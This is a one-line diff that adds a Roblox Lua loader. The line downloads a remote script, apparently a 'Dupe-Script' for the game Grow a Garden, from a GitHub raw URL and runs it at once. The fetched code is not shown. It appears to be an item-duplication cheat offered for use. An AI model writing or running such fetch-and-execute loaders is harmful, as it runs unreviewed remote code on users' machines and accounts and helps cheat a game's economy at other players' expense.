@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/okayysy/Dupe-Script/refs/heads/main/Script/GrowAGarden.lua", true))()
